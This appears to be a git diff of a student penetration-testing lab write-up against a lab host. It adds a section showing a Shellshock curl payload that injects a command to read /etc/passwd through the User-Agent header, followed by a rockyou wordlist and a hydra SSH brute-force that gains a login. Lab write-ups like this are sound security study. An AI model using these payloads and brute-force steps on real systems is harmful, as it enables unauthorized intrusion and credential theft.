@@ -19,7 +19,7 @@ Apache 2.4.52
 <img width="760" height="186" alt="image" src="https://github.com/user-attachments/assets/5cd20973-7b0b-48ea-a1f0-ad16883ad1f7" />
 
 
-## Part 2
+## Part 2 - Dealing with Targets and Scans
 
 Install nmaptocsv using the following commands
 ```
@@ -44,7 +44,7 @@ sudo pip install nmaptocsv -break-system-packages
 <img width="771" height="134" alt="image" src="https://github.com/user-attachments/assets/19cac8cf-f564-40d9-b26a-1b230779411d" />
 
 
-## Part 3
+## Part 3 -  Vulnerability Detection
 
 OpenSSH 5.3 (protocol 2.0)
 * Remote code execution
@@ -57,7 +57,7 @@ Apache httpd 2.2.15 (CentOS)
 * Authentication Bypass
 * [source](https://httpd.apache.org/security/vulnerabilities_22.html#:~:text=moderate:%20mod_dav%20crash%20(CVE%2D,Affects)  )
 
-## Part 4
+## Part 4 - Remote Code Execution Vulnerability
 
 * testing some things
 
@@ -98,5 +98,52 @@ Apache httpd 2.2.15 (CentOS)
 
 <img width="554" height="56" alt="image" src="https://github.com/user-attachments/assets/1be12c36-344c-41e5-9a6c-33f8bcf935b5" />
 
-## Part 5
+## Part 5 - The foothold
+
+* Building a password list
+
+`curl -H 'UserAgent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' http://10.0.5.23/cgi-bin/status -k --output passwd.txt `
+
+`cat passwd.txt`
+
+<img width="1015" height="681" alt="image" src="https://github.com/user-attachments/assets/3d7b88b2-3bba-4696-b10d-331db52544d4" />
+
+* copy rockyou file to current directory
+
+`cp /usr/share/wordlists/rockyou.txt.gz rockyou.txt.gz `
+
+<img width="467" height="46" alt="image" src="https://github.com/user-attachments/assets/e625cc86-751a-4023-8821-ea6c7fc64895" />
+
+* unzip it
+
+`gzip -d rockyou.txt.gz`
+
+* put mentions of samwise account into a doc of possible passwords
+
+`grep -i 'samwise' rockyou.txt > possiblesamwise.txt`
+
+<img width="387" height="484" alt="image" src="https://github.com/user-attachments/assets/162afa20-6534-45a4-af06-06b227640470" />
+
+* update settings to allow hyra to run 
+
+`kali-tweaks`
+
+Hardening -> SSH Client
+
+<img width="770" height="288" alt="image" src="https://github.com/user-attachments/assets/35d82a6b-3989-40ee-945d-39f094b272cb" />
+
+* brute force using hydra
+
+`hydra -l samwise -P samwisepasswords.txt 10.0.5.23 -t 4 ssh`
+
+<img width="766" height="187" alt="image" src="https://github.com/user-attachments/assets/8c448f6d-182e-4e50-baee-5a0f61fc01e2" />
+
+wow that was easy and we can ssh in!
+
+
+
+
+
+
+
 
